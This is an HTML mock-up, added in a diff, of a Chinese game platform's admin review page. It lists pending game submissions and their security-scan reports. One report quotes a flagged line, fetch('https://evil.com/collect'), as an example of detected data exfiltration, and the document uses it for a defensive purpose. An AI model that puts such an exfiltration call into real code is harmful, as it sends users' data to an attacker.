@@ -1,0 +1,765 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+
+  <script src="https://lf-code-agent.coze.cn/obj/x-ai-cn/cdn/jquery/jquery-3.7.1.min.js"></script>
+  <script src="https://lf-code-agent.coze.cn/obj/x-ai-cn/cdn/lucide/lucide-1.11.0.min.js"></script>
+  <script src="https://lf-code-agent.coze.cn/obj/x-ai-cn/cdn/tailwindcss/tailwindcss-browser-4.2.4.min.js"></script>
+
+  <style type="text/tailwindcss">
+    @theme {
+      /* === 品牌色：烬火橙（暗夜余烬） === */
+      --color-primary:              #F97316;
+      --color-primary-container:    #7C2D12;
+      --color-on-primary:           #201207;
+      /* === 背景 / 表面（中性冷调深色阶梯） === */
+      --color-background:                 #1C1E22;
+      --color-surface-container-lowest:   #17181C;
+      --color-surface:                    #22242A;
+      --color-surface-container:          #26282F;
+      --color-surface-container-high:     #2C2E36;
+      --color-surface-container-highest:  #33363F;
+      /* === 文字 === */
+      --color-on-surface:           #E7E9EE;
+      --color-on-surface-variant:   #9BA1AD;
+      /* === 功能色 === */
+      --color-success:  #22c55e;
+      --color-error:    #ef4444;
+      --color-warning:  #f59e0b;
+      /* === 边框 === */
+      --color-outline:          #3A3D46;
+      --color-outline-variant:  #2A2D34;
+      /* === 圆角 === */
+      --radius-sm:   0.375rem;
+      --radius-md:   0.5rem;
+      --radius-lg:   0.75rem;
+      --radius-xl:   1rem;
+      --radius-2xl:  1.25rem;
+      --radius-full: 9999px;
+      /* === 阴影（深色主题加重） === */
+      --shadow-card:   0 2px 8px rgba(0,0,0,0.35);
+      --shadow-float:  0 10px 25px rgba(0,0,0,0.45);
+      --shadow-dialog: 0 25px 50px rgba(0,0,0,0.55);
+      --shadow-glow:   0 0 20px rgba(249,115,22,0.35);
+      /* === 字体 === */
+      --font-sans: "Noto Sans SC", system-ui, sans-serif;
+    }
+  </style>
+
+  <!-- 图片兜底 -->
+  <script>
+    document.addEventListener('error', function (e) {
+      const img = e.target;
+      if (img.tagName !== 'IMG' || img.dataset.fallback) return;
+      img.dataset.fallback = '1';
+      const esc = s => s.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+      const cat = img.getAttribute('data-category') || '其他';
+      const alt = img.getAttribute('alt') || '';
+      const label = esc(alt.length > 8 ? alt.slice(0, 8) + '…' : alt);
+      const icons = { '人物': '👤', '自然风景': '🏞', '动物': '🐾', '建筑城市': '🏙', '运动体育': '⚽', '交通工具': '🚗', '食物': '🍽', '服饰时尚': '👗', '商业科技': '💼', '游戏娱乐': '🎮', '艺术': '🎨', '其他': '🖼' };
+      const icon = icons[cat] || '🖼';
+      const w = img.width || 400, h = img.height || 300;
+      const svg = `<svg xmlns="http://www.w3.org/2000/svg" width="${w}" height="${h}"><rect width="100%" height="100%" fill="%23f3f4f6"/><text x="50%" y="45%" text-anchor="middle" font-size="${Math.min(w, h) * 0.18}" dominant-baseline="central">${icon}</text><text x="50%" y="68%" text-anchor="middle" font-size="${Math.min(w, h) * 0.07}" fill="%239ca3af" font-family="system-ui,sans-serif" dominant-baseline="central">${label}</text></svg>`;
+      img.src = 'data:image/svg+xml,' + svg;
+    }, true);
+  </script>
+</head>
+
+<body class="bg-background text-on-surface font-sans">
+
+  <!-- @nav:start 导航组件（当前页：审核中心，其余菜单为灰色未选中态） -->
+  <header class="relative bg-surface/90 backdrop-blur sticky top-0 z-40 h-16 flex items-center justify-between px-4 md:px-6 border-b border-outline-variant/20">
+    <div class="max-w-7xl w-full mx-auto flex items-center justify-between">
+      <a href="games.html" class="flex items-center gap-2">
+        <span class="w-9 h-9 rounded-lg bg-primary flex items-center justify-center shadow-glow">
+          <i data-lucide="flame" class="w-5 h-5 text-on-primary"></i>
+        </span>
+        <span class="font-bold text-lg tracking-wide">烬火游戏</span>
+      </a>
+      <!-- 桌面端导航 -->
+      <nav class="hidden md:flex items-center gap-1">
+        <a href="games.html" class="px-3 py-1.5 text-sm font-medium rounded-md text-on-surface-variant hover:text-on-surface hover:bg-surface-container transition-colors">
+          <i data-lucide="gamepad" class="w-4 h-4 inline-block align-[-2px] mr-1"></i>游戏中心
+        </a>
+        <a href="workshop.html" class="px-3 py-1.5 text-sm font-medium rounded-md text-on-surface-variant hover:text-on-surface hover:bg-surface-container transition-colors">
+          <i data-lucide="hammer" class="w-4 h-4 inline-block align-[-2px] mr-1"></i>创作工坊
+        </a>
+        <a href="admin-games.html" class="px-3 py-1.5 text-sm font-medium rounded-md text-primary bg-primary/10" aria-current="page">
+          <i data-lucide="shield-check" class="w-4 h-4 inline-block align-[-2px] mr-1"></i>审核中心
+        </a>
+      </nav>
+      <div class="hidden md:flex items-center gap-3">
+        <div class="flex items-center gap-1.5 px-3 py-1.5 rounded-full bg-surface-container">
+          <i data-lucide="coins" class="w-4 h-4 text-warning"></i>
+          <span class="text-sm font-semibold text-warning">1,280</span>
+          <span class="text-xs text-on-surface-variant">火币</span>
+        </div>
+        <div class="w-9 h-9 rounded-full bg-primary-container flex items-center justify-center font-bold text-on-surface" title="小初">初</div>
+      </div>
+      <!-- 移动端汉堡按钮 -->
+      <button id="btn-mobile-nav" class="md:hidden w-10 h-10 rounded-md bg-surface-container flex items-center justify-center text-on-surface" aria-label="打开菜单">
+        <i data-lucide="menu" class="w-5 h-5"></i>
+      </button>
+    </div>
+    <!-- 移动端抽屉菜单 -->
+    <div id="nav-mobile-drawer" class="hidden md:hidden absolute top-16 left-0 right-0 bg-surface border-b border-outline-variant/30 shadow-float">
+      <nav class="flex flex-col p-4 gap-1">
+        <a href="games.html" class="flex items-center gap-2 px-3 py-2.5 text-sm font-medium rounded-md text-on-surface-variant hover:text-on-surface hover:bg-surface-container transition-colors">
+          <i data-lucide="gamepad" class="w-4 h-4"></i>游戏中心
+        </a>
+        <a href="workshop.html" class="flex items-center gap-2 px-3 py-2.5 text-sm font-medium rounded-md text-on-surface-variant hover:text-on-surface hover:bg-surface-container transition-colors">
+          <i data-lucide="hammer" class="w-4 h-4"></i>创作工坊
+        </a>
+        <a href="admin-games.html" class="flex items-center gap-2 px-3 py-2.5 text-sm font-medium rounded-md text-primary bg-primary/10" aria-current="page">
+          <i data-lucide="shield-check" class="w-4 h-4"></i>审核中心
+        </a>
+      </nav>
+      <div class="flex items-center justify-between px-4 pb-4">
+        <div class="flex items-center gap-1.5 px-3 py-1.5 rounded-full bg-surface-container">
+          <i data-lucide="coins" class="w-4 h-4 text-warning"></i>
+          <span class="text-sm font-semibold text-warning">1,280</span>
+          <span class="text-xs text-on-surface-variant">火币</span>
+        </div>
+        <div class="flex items-center gap-2">
+          <span class="text-sm text-on-surface-variant">小初</span>
+          <div class="w-8 h-8 rounded-full bg-primary-container flex items-center justify-center font-bold text-on-surface text-sm" title="小初">初</div>
+        </div>
+      </div>
+    </div>
+  </header>
+  <!-- @nav:end 导航组件 -->
+
+  <main class="max-w-7xl mx-auto w-full px-4 md:px-6 py-5 md:py-8 min-h-[calc(100vh-4rem)]">
+    <!-- @main-content:start -->
+
+    <!-- ===== 页面标题 ===== -->
+    <div>
+      <h1 class="text-2xl font-bold text-on-surface">审核中心</h1>
+      <p class="text-sm text-on-surface-variant mt-1">审核作者提交的 H5 游戏，确认安检通过后即可上架到游戏中心</p>
+    </div>
+
+    <!-- ===== 顶部统计：4 张 StatCard（移动端 2 列 / 桌面端 4 列） ===== -->
+    <section class="mt-5 md:mt-6 grid grid-cols-2 lg:grid-cols-4 gap-3 md:gap-4">
+      <!-- 统计卡-待审核 -->
+      <div class="rounded-lg bg-surface border border-outline-variant/20 p-4 flex items-center gap-3">
+        <span class="w-10 h-10 rounded-md bg-primary/10 flex items-center justify-center shrink-0">
+          <i data-lucide="inbox" class="w-5 h-5 text-primary"></i>
+        </span>
+        <div class="min-w-0">
+          <div id="stat-pending-num" class="text-xl md:text-2xl font-bold text-on-surface leading-tight">3</div>
+          <div class="text-xs text-on-surface-variant mt-0.5">待审核</div>
+        </div>
+      </div>
+      <!-- 统计卡-今日通过 -->
+      <div class="rounded-lg bg-surface border border-outline-variant/20 p-4 flex items-center gap-3">
+        <span class="w-10 h-10 rounded-md bg-success/10 flex items-center justify-center shrink-0">
+          <i data-lucide="check-circle" class="w-5 h-5 text-success"></i>
+        </span>
+        <div class="min-w-0">
+          <div id="stat-today-pass-num" class="text-xl md:text-2xl font-bold text-on-surface leading-tight">5</div>
+          <div class="text-xs text-on-surface-variant mt-0.5">今日通过</div>
+        </div>
+      </div>
+      <!-- 统计卡-今日拒绝 -->
+      <div class="rounded-lg bg-surface border border-outline-variant/20 p-4 flex items-center gap-3">
+        <span class="w-10 h-10 rounded-md bg-error/10 flex items-center justify-center shrink-0">
+          <i data-lucide="x-circle" class="w-5 h-5 text-error"></i>
+        </span>
+        <div class="min-w-0">
+          <div id="stat-today-reject-num" class="text-xl md:text-2xl font-bold text-on-surface leading-tight">1</div>
+          <div class="text-xs text-on-surface-variant mt-0.5">今日拒绝</div>
+        </div>
+      </div>
+      <!-- 统计卡-已上架游戏 -->
+      <div class="rounded-lg bg-surface border border-outline-variant/20 p-4 flex items-center gap-3">
+        <span class="w-10 h-10 rounded-md bg-surface-container flex items-center justify-center shrink-0">
+          <i data-lucide="gamepad" class="w-5 h-5 text-on-surface-variant"></i>
+        </span>
+        <div class="min-w-0">
+          <div id="stat-live-num" class="text-xl md:text-2xl font-bold text-on-surface leading-tight">42</div>
+          <div class="text-xs text-on-surface-variant mt-0.5">已上架游戏</div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ===== 工具行：审核状态 Tab + 搜索框（移动端上下堆叠 / 桌面端同行两端对齐） ===== -->
+    <section class="mt-6 md:mt-8 flex flex-col md:flex-row md:items-center md:justify-between gap-3">
+      <!-- Tab：待审核 / 已通过 / 已拒绝（移动端可横向滚动） -->
+      <div id="tabs-review" class="flex gap-2 overflow-x-auto pb-1 -mb-1">
+        <button id="tab-pending" data-panel="panel-pending" class="tab-btn shrink-0 px-3.5 py-2 rounded-md text-sm font-medium text-primary bg-primary/10 transition-colors">
+          待审核 <span id="tab-pending-num" class="ml-0.5 font-semibold">3</span>
+        </button>
+        <button id="tab-approved" data-panel="panel-approved" class="tab-btn shrink-0 px-3.5 py-2 rounded-md text-sm font-medium text-on-surface-variant hover:bg-surface-container transition-colors">
+          已通过 <span id="tab-approved-num" class="ml-0.5">42</span>
+        </button>
+        <button id="tab-rejected" data-panel="panel-rejected" class="tab-btn shrink-0 px-3.5 py-2 rounded-md text-sm font-medium text-on-surface-variant hover:bg-surface-container transition-colors">
+          已拒绝 <span id="tab-rejected-num" class="ml-0.5">1</span>
+        </button>
+      </div>
+      <!-- 搜索框：搜游戏名 / 作者 -->
+      <div class="relative md:w-72 shrink-0">
+        <i data-lucide="search" class="w-4 h-4 absolute left-3 top-1/2 -translate-y-1/2 text-on-surface-variant/50 pointer-events-none"></i>
+        <input id="input-search" type="text" placeholder="搜游戏名 / 作者"
+               class="w-full bg-surface-container border-none rounded-md pl-9 pr-3 py-2 text-sm text-on-surface placeholder:text-on-surface-variant/50 focus:outline-none focus:ring-2 focus:ring-primary/30 transition-colors" />
+      </div>
+    </section>
+
+    <!-- ===== 审核列表（Tab 对应面板） ===== -->
+    <section class="mt-4">
+      <!-- 面板：待审核 -->
+      <div id="panel-pending" class="space-y-3">
+
+        <!-- 列表-待审1：我的像素跑酷（作者：像素喵，安检通过） -->
+        <article id="review-card-1" data-name="我的像素跑酷" data-author="像素喵"
+                 class="review-card rounded-lg bg-surface border border-outline-variant/20 overflow-hidden">
+          <div class="p-4 flex flex-wrap items-center gap-4">
+            <!-- 封面小图 -->
+            <img src="https://picsum.photos/seed/pixel-runner/280/160" alt="像素风格跑酷游戏封面截图"
+                 data-category="游戏娱乐" class="w-28 aspect-video rounded-md object-cover bg-surface-container shrink-0" />
+            <!-- 信息区 -->
+            <div class="flex-1 min-w-[13rem]">
+              <div class="flex items-center gap-2 flex-wrap">
+                <h3 class="text-base font-semibold text-on-surface">我的像素跑酷</h3>
+                <!-- 引擎徽章：GDevelop（outline 描边款） -->
+                <span class="inline-flex items-center px-2 py-0.5 rounded-sm text-xs font-medium border border-outline-variant/40 text-on-surface-variant">GDevelop</span>
+              </div>
+              <div class="mt-1.5 flex flex-wrap items-center gap-x-4 gap-y-1 text-xs text-on-surface-variant">
+                <span class="inline-flex items-center gap-1"><i data-lucide="user" class="w-3 h-3"></i>像素喵</span>
+                <span class="inline-flex items-center gap-1"><i data-lucide="clock" class="w-3 h-3"></i>提交于 2025-06-12 09:24</span>
+                <span class="inline-flex items-center gap-1"><i data-lucide="package" class="w-3 h-3"></i>包体 8.6MB</span>
+              </div>
+              <div class="mt-2">
+                <!-- 安检结果徽章：通过 / 拒绝后由脚本替换为对应状态 -->
+                <span id="badge-status-1" class="badge-status inline-flex items-center gap-1 px-2 py-0.5 rounded-sm text-xs font-medium bg-success/15 text-success">
+                  <i data-lucide="check-circle" class="w-3 h-3"></i>安检通过
+                </span>
+              </div>
+            </div>
+            <!-- 展开详情按钮 -->
+            <button id="btn-expand-1" class="btn-expand shrink-0 w-9 h-9 rounded-md bg-surface-container flex items-center justify-center text-on-surface-variant hover:text-on-surface hover:bg-surface-container-high transition-colors" aria-label="展开安检详情">
+              <i data-lucide="chevron-down" class="w-4 h-4"></i>
+            </button>
+          </div>
+          <!-- 详情面板：安检报告 + 审核操作（移动端单列堆叠 / 桌面端左右排布） -->
+          <div id="detail-1" class="review-detail hidden border-t border-outline-variant/20 p-4 flex flex-col gap-4 md:flex-row md:items-center md:justify-between">
+            <div class="min-w-0">
+              <h4 class="text-xs font-semibold text-on-surface-variant uppercase tracking-wide mb-2">安检报告</h4>
+              <ul class="space-y-1.5">
+                <!-- 安检报告-项1：包体积 -->
+                <li class="flex items-center gap-2 text-sm text-on-surface">
+                  <i data-lucide="check" class="w-4 h-4 text-success shrink-0"></i>
+                  <span>包大小 8.6MB</span><span class="text-xs text-on-surface-variant">（≤ 50MB）</span>
+                </li>
+                <!-- 安检报告-项2：文件数量 -->
+                <li class="flex items-center gap-2 text-sm text-on-surface">
+                  <i data-lucide="check" class="w-4 h-4 text-success shrink-0"></i>
+                  <span>文件数 128</span><span class="text-xs text-on-surface-variant">（≤ 500）</span>
+                </li>
+                <!-- 安检报告-项3：入口文件 -->
+                <li class="flex items-center gap-2 text-sm text-on-surface">
+                  <i data-lucide="check" class="w-4 h-4 text-success shrink-0"></i>
+                  <span>index.html 入口存在</span>
+                </li>
+                <!-- 安检报告-项4：文件类型 -->
+                <li class="flex items-center gap-2 text-sm text-on-surface">
+                  <i data-lucide="check" class="w-4 h-4 text-success shrink-0"></i>
+                  <span>文件类型白名单</span><span class="text-xs text-on-surface-variant">（仅允许 html/js/css/图片/音频）</span>
+                </li>
+                <!-- 安检报告-项5：路径安全 -->
+                <li class="flex items-center gap-2 text-sm text-on-surface">
+                  <i data-lucide="check" class="w-4 h-4 text-success shrink-0"></i>
+                  <span>无路径穿越</span><span class="text-xs text-on-surface-variant">（../ 检测通过）</span>
+                </li>
+                <!-- 安检报告-项6：危险代码 -->
+                <li class="flex items-center gap-2 text-sm text-on-surface">
+                  <i data-lucide="check" class="w-4 h-4 text-success shrink-0"></i>
+                  <span>危险代码 0 命中</span><span class="text-xs text-on-surface-variant">（外链请求 / eval / 混淆检测）</span>
+                </li>
+              </ul>
+            </div>
+            <!-- 操作按钮 -->
+            <div class="flex items-center gap-2 shrink-0">
+              <button id="btn-pass-1" class="bg-success text-white px-4 py-2 rounded-md text-sm font-medium hover:opacity-90 active:scale-[0.98] transition-all inline-flex items-center gap-1.5">
+                <i data-lucide="check" class="w-3.5 h-3.5"></i>通过
+              </button>
+              <button id="btn-reject-1" class="border border-error/30 text-error px-4 py-2 rounded-md text-sm font-medium hover:bg-error/10 active:scale-[0.98] transition-all inline-flex items-center gap-1.5">
+                <i data-lucide="x" class="w-3.5 h-3.5"></i>拒绝
+              </button>
+            </div>
+          </div>
+        </article>
+
+                <!-- 列表-待审2：炎狱勇者 demo（作者：炎狱组，检出风险项） -->
+        <article id="review-card-2" data-name="炎狱勇者 demo" data-author="炎狱组"
+                 class="review-card rounded-lg bg-surface border border-outline-variant/20 overflow-hidden">
+          <div class="p-4 flex flex-wrap items-center gap-4">
+            <!-- 封面小图 -->
+            <img src="https://picsum.photos/seed/inferno-hero/280/160" alt="火山冒险动作游戏炎狱勇者封面"
+                 data-category="游戏娱乐" class="w-28 aspect-video rounded-md object-cover bg-surface-container shrink-0" />
+            <!-- 信息区 -->
+            <div class="flex-1 min-w-[13rem]">
+              <div class="flex items-center gap-2 flex-wrap">
+                <h3 class="text-base font-semibold text-on-surface">炎狱勇者 demo</h3>
+                <!-- 引擎徽章：GDevelop（outline 描边款） -->
+                <span class="inline-flex items-center px-2 py-0.5 rounded-sm text-xs font-medium border border-outline-variant/40 text-on-surface-variant">GDevelop</span>
+              </div>
+              <div class="mt-1.5 flex flex-wrap items-center gap-x-4 gap-y-1 text-xs text-on-surface-variant">
+                <span class="inline-flex items-center gap-1"><i data-lucide="user" class="w-3 h-3"></i>炎狱组</span>
+                <span class="inline-flex items-center gap-1"><i data-lucide="clock" class="w-3 h-3"></i>提交于 2025-06-12 08:47</span>
+                <span class="inline-flex items-center gap-1"><i data-lucide="package" class="w-3 h-3"></i>包体 12.4MB</span>
+              </div>
+              <div class="mt-2">
+                <!-- 安检结果徽章：检出风险项（warning） -->
+                <span id="badge-status-2" class="badge-status inline-flex items-center gap-1 px-2 py-0.5 rounded-sm text-xs font-medium bg-warning/15 text-warning">
+                  <i data-lucide="alert-triangle" class="w-3 h-3"></i>检出风险项
+                </span>
+              </div>
+            </div>
+            <!-- 展开详情按钮 -->
+            <button id="btn-expand-2" class="btn-expand shrink-0 w-9 h-9 rounded-md bg-surface-container flex items-center justify-center text-on-surface-variant hover:text-on-surface hover:bg-surface-container-high transition-colors" aria-label="展开安检详情">
+              <i data-lucide="chevron-down" class="w-4 h-4"></i>
+            </button>
+          </div>
+          <!-- 详情面板：安检报告 + 危险代码命中 + 审核操作（移动端单列堆叠） -->
+          <div id="detail-2" class="review-detail hidden border-t border-outline-variant/20 p-4 flex flex-col gap-4">
+            <div class="grid grid-cols-1 lg:grid-cols-2 gap-4">
+              <!-- 左：安检报告列表 -->
+              <div class="min-w-0">
+                <h4 class="text-xs font-semibold text-on-surface-variant uppercase tracking-wide mb-2">安检报告</h4>
+                <ul class="space-y-1.5">
+                  <!-- 安检报告-项1：包体积 -->
+                  <li class="flex items-center gap-2 text-sm text-on-surface">
+                    <i data-lucide="check" class="w-4 h-4 text-success shrink-0"></i>
+                    <span>包大小 12.4MB</span><span class="text-xs text-on-surface-variant">（≤ 50MB）</span>
+                  </li>
+                  <!-- 安检报告-项2：文件数量 -->
+                  <li class="flex items-center gap-2 text-sm text-on-surface">
+                    <i data-lucide="check" class="w-4 h-4 text-success shrink-0"></i>
+                    <span>文件数 210</span><span class="text-xs text-on-surface-variant">（≤ 500）</span>
+                  </li>
+                  <!-- 安检报告-项3：入口文件 -->
+                  <li class="flex items-center gap-2 text-sm text-on-surface">
+                    <i data-lucide="check" class="w-4 h-4 text-success shrink-0"></i>
+                    <span>index.html 入口存在</span>
+                  </li>
+                  <!-- 安检报告-项4：危险代码命中 -->
+                  <li class="flex items-center gap-2 text-sm text-on-surface">
+                    <i data-lucide="x" class="w-4 h-4 text-error shrink-0"></i>
+                    <span>危险代码 1 处命中</span><span class="text-xs text-on-surface-variant">（详见右侧报告）</span>
+                  </li>
+                </ul>
+              </div>
+              <!-- 右：危险代码命中块 -->
+              <div class="min-w-0 rounded-md bg-error/10 border border-error/30 p-3">
+                <div class="flex items-center gap-2">
+                  <i data-lucide="alert-triangle" class="w-4 h-4 text-error shrink-0"></i>
+                  <span class="text-sm font-semibold text-error">危险代码命中 1 处</span>
+                </div>
+                <!-- 命中代码位置（等宽字体展示） -->
+                <pre class="mt-2 px-2.5 py-2 rounded-sm bg-surface-container-lowest overflow-x-auto text-xs font-mono text-error whitespace-pre">fetch('https://evil.com/collect') @ js/main.js:42</pre>
+                <p class="mt-2 text-xs text-on-surface-variant">外链数据收集，违反网络白名单，建议拒绝</p>
+              </div>
+            </div>
+            <!-- 操作按钮：拒绝高亮 + 仍要通过弱化描边 -->
+            <div class="flex flex-wrap items-center justify-end gap-2 border-t border-outline-variant/20 pt-3">
+              <button id="btn-pass-2" class="border border-outline-variant/40 text-on-surface-variant px-4 py-2 rounded-md text-sm font-medium hover:text-on-surface hover:bg-surface-container active:scale-[0.98] transition-all inline-flex items-center gap-1.5">
+                <i data-lucide="shield-check" class="w-3.5 h-3.5"></i>仍要通过
+              </button>
+              <button id="btn-reject-2" class="bg-error text-white px-4 py-2 rounded-md text-sm font-medium hover:opacity-90 active:scale-[0.98] transition-all inline-flex items-center gap-1.5">
+                <i data-lucide="x" class="w-3.5 h-3.5"></i>拒绝
+              </button>
+            </div>
+          </div>
+        </article>
+
+                <!-- 列表-待审3：矿洞消消乐（作者：矿工老王，安检通过） -->
+        <article id="review-card-3" data-name="矿洞消消乐" data-author="矿工老王"
+                 class="review-card rounded-lg bg-surface border border-outline-variant/20 overflow-hidden">
+          <div class="p-4 flex flex-wrap items-center gap-4">
+            <!-- 封面小图 -->
+            <img src="https://picsum.photos/seed/mine-match/280/160" alt="矿洞主题三消益智游戏封面截图"
+                 data-category="游戏娱乐" class="w-28 aspect-video rounded-md object-cover bg-surface-container shrink-0" />
+            <!-- 信息区 -->
+            <div class="flex-1 min-w-[13rem]">
+              <div class="flex items-center gap-2 flex-wrap">
+                <h3 class="text-base font-semibold text-on-surface">矿洞消消乐</h3>
+                <!-- 引擎徽章：官方模板（primary 主色款） -->
+                <span class="inline-flex items-center px-2 py-0.5 rounded-sm text-xs font-medium bg-primary/15 text-primary">官方模板</span>
+              </div>
+              <div class="mt-1.5 flex flex-wrap items-center gap-x-4 gap-y-1 text-xs text-on-surface-variant">
+                <span class="inline-flex items-center gap-1"><i data-lucide="user" class="w-3 h-3"></i>矿工老王</span>
+                <span class="inline-flex items-center gap-1"><i data-lucide="clock" class="w-3 h-3"></i>提交于 2025-06-11 21:15</span>
+                <span class="inline-flex items-center gap-1"><i data-lucide="package" class="w-3 h-3"></i>包体 4.2MB</span>
+              </div>
+              <div class="mt-2">
+                <!-- 安检结果徽章：通过 / 拒绝后由脚本替换为对应状态 -->
+                <span id="badge-status-3" class="badge-status inline-flex items-center gap-1 px-2 py-0.5 rounded-sm text-xs font-medium bg-success/15 text-success">
+                  <i data-lucide="check-circle" class="w-3 h-3"></i>安检通过
+                </span>
+              </div>
+            </div>
+            <!-- 展开详情按钮 -->
+            <button id="btn-expand-3" class="btn-expand shrink-0 w-9 h-9 rounded-md bg-surface-container flex items-center justify-center text-on-surface-variant hover:text-on-surface hover:bg-surface-container-high transition-colors" aria-label="展开安检详情">
+              <i data-lucide="chevron-down" class="w-4 h-4"></i>
+            </button>
+          </div>
+          <!-- 详情面板：安检报告 + 审核操作（移动端单列堆叠 / 桌面端左右排布） -->
+          <div id="detail-3" class="review-detail hidden border-t border-outline-variant/20 p-4 flex flex-col gap-4 md:flex-row md:items-center md:justify-between">
+            <div class="min-w-0">
+              <h4 class="text-xs font-semibold text-on-surface-variant uppercase tracking-wide mb-2">安检报告</h4>
+              <ul class="space-y-1.5">
+                <!-- 安检报告-项1：包体积 -->
+                <li class="flex items-center gap-2 text-sm text-on-surface">
+                  <i data-lucide="check" class="w-4 h-4 text-success shrink-0"></i>
+                  <span>包大小 4.2MB</span><span class="text-xs text-on-surface-variant">（≤ 50MB）</span>
+                </li>
+                <!-- 安检报告-项2：文件数量 -->
+                <li class="flex items-center gap-2 text-sm text-on-surface">
+                  <i data-lucide="check" class="w-4 h-4 text-success shrink-0"></i>
+                  <span>文件数 96</span><span class="text-xs text-on-surface-variant">（≤ 500）</span>
+                </li>
+                <!-- 安检报告-项3：入口文件 -->
+                <li class="flex items-center gap-2 text-sm text-on-surface">
+                  <i data-lucide="check" class="w-4 h-4 text-success shrink-0"></i>
+                  <span>index.html 入口存在</span>
+                </li>
+                <!-- 安检报告-项4：文件类型 -->
+                <li class="flex items-center gap-2 text-sm text-on-surface">
+                  <i data-lucide="check" class="w-4 h-4 text-success shrink-0"></i>
+                  <span>文件类型白名单</span><span class="text-xs text-on-surface-variant">（仅允许 html/js/css/图片/音频）</span>
+                </li>
+                <!-- 安检报告-项5：路径安全 -->
+                <li class="flex items-center gap-2 text-sm text-on-surface">
+                  <i data-lucide="check" class="w-4 h-4 text-success shrink-0"></i>
+                  <span>无路径穿越</span><span class="text-xs text-on-surface-variant">（../ 检测通过）</span>
+                </li>
+                <!-- 安检报告-项6：危险代码 -->
+                <li class="flex items-center gap-2 text-sm text-on-surface">
+                  <i data-lucide="check" class="w-4 h-4 text-success shrink-0"></i>
+                  <span>危险代码 0 命中</span><span class="text-xs text-on-surface-variant">（外链请求 / eval / 混淆检测）</span>
+                </li>
+              </ul>
+            </div>
+            <!-- 操作按钮 -->
+            <div class="flex items-center gap-2 shrink-0">
+              <button id="btn-pass-3" class="bg-success text-white px-4 py-2 rounded-md text-sm font-medium hover:opacity-90 active:scale-[0.98] transition-all inline-flex items-center gap-1.5">
+                <i data-lucide="check" class="w-3.5 h-3.5"></i>通过
+              </button>
+              <button id="btn-reject-3" class="border border-error/30 text-error px-4 py-2 rounded-md text-sm font-medium hover:bg-error/10 active:scale-[0.98] transition-all inline-flex items-center gap-1.5">
+                <i data-lucide="x" class="w-3.5 h-3.5"></i>拒绝
+              </button>
+            </div>
+          </div>
+        </article>
+
+        <!-- 待审清空提示：全部处理完后由脚本展示 -->
+        <div id="panel-pending-empty" class="hidden rounded-lg bg-surface border border-outline-variant/20 p-10 text-center">
+          <i data-lucide="check-check" class="w-8 h-8 text-success mx-auto"></i>
+          <p class="mt-2 text-sm font-medium text-on-surface">待审队列已清空</p>
+          <p class="mt-1 text-xs text-on-surface-variant">所有提交均已处理，可切换「已通过 / 已拒绝」查看历史记录</p>
+        </div>
+      </div>
+
+            <!-- 面板：已通过（mock：已通过 42 条中展示 4 条） -->
+      <div id="panel-approved" class="hidden space-y-3">
+
+        <!-- 列表-已通过1：星际拾荒者（作者：垃圾佬） -->
+        <article class="review-card rounded-lg bg-surface border border-outline-variant/20 p-4 flex flex-wrap items-center gap-4" data-name="星际拾荒者" data-author="垃圾佬">
+          <img src="https://picsum.photos/seed/scavenger/280/160" alt="太空拾荒题材冒险游戏封面截图"
+               data-category="游戏娱乐" class="w-28 aspect-video rounded-md object-cover bg-surface-container shrink-0" />
+          <div class="flex-1 min-w-[13rem]">
+            <div class="flex items-center gap-2 flex-wrap">
+              <h3 class="text-base font-semibold text-on-surface">星际拾荒者</h3>
+              <span class="inline-flex items-center px-2 py-0.5 rounded-sm text-xs font-medium border border-outline-variant/40 text-on-surface-variant">GDevelop</span>
+            </div>
+            <div class="mt-1.5 flex flex-wrap items-center gap-x-4 gap-y-1 text-xs text-on-surface-variant">
+              <span class="inline-flex items-center gap-1"><i data-lucide="user" class="w-3 h-3"></i>垃圾佬</span>
+              <span class="inline-flex items-center gap-1"><i data-lucide="clock" class="w-3 h-3"></i>上架于 2025-06-10</span>
+              <span class="inline-flex items-center gap-1"><i data-lucide="package" class="w-3 h-3"></i>包体 15.2MB</span>
+            </div>
+            <div class="mt-2">
+              <span class="inline-flex items-center gap-1 px-2 py-0.5 rounded-sm text-xs font-medium bg-success/15 text-success"><i data-lucide="check-circle" class="w-3 h-3"></i>已上架</span>
+            </div>
+          </div>
+        </article>
+
+        <!-- 列表-已通过2：云端农场物语（作者：种菜达人） -->
+        <article class="review-card rounded-lg bg-surface border border-outline-variant/20 p-4 flex flex-wrap items-center gap-4" data-name="云端农场物语" data-author="种菜达人">
+          <img src="https://picsum.photos/seed/cloud-farm/280/160" alt="田园经营养成类游戏云端农场封面"
+               data-category="游戏娱乐" class="w-28 aspect-video rounded-md object-cover bg-surface-container shrink-0" />
+          <div class="flex-1 min-w-[13rem]">
+            <div class="flex items-center gap-2 flex-wrap">
+              <h3 class="text-base font-semibold text-on-surface">云端农场物语</h3>
+              <span class="inline-flex items-center px-2 py-0.5 rounded-sm text-xs font-medium bg-primary/15 text-primary">官方模板</span>
+            </div>
+            <div class="mt-1.5 flex flex-wrap items-center gap-x-4 gap-y-1 text-xs text-on-surface-variant">
+              <span class="inline-flex items-center gap-1"><i data-lucide="user" class="w-3 h-3"></i>种菜达人</span>
+              <span class="inline-flex items-center gap-1"><i data-lucide="clock" class="w-3 h-3"></i>上架于 2025-06-09</span>
+              <span class="inline-flex items-center gap-1"><i data-lucide="package" class="w-3 h-3"></i>包体 6.8MB</span>
+            </div>
+            <div class="mt-2">
+              <span class="inline-flex items-center gap-1 px-2 py-0.5 rounded-sm text-xs font-medium bg-success/15 text-success"><i data-lucide="check-circle" class="w-3 h-3"></i>已上架</span>
+            </div>
+          </div>
+        </article>
+
+        <!-- 列表-已通过3：机甲竞技场（作者：钢铁洪流） -->
+        <article class="review-card rounded-lg bg-surface border border-outline-variant/20 p-4 flex flex-wrap items-center gap-4" data-name="机甲竞技场" data-author="钢铁洪流">
+          <img src="https://picsum.photos/seed/mecha-arena/280/160" alt="机甲对战竞技游戏机甲竞技场封面"
+               data-category="游戏娱乐" class="w-28 aspect-video rounded-md object-cover bg-surface-container shrink-0" />
+          <div class="flex-1 min-w-[13rem]">
+            <div class="flex items-center gap-2 flex-wrap">
+              <h3 class="text-base font-semibold text-on-surface">机甲竞技场</h3>
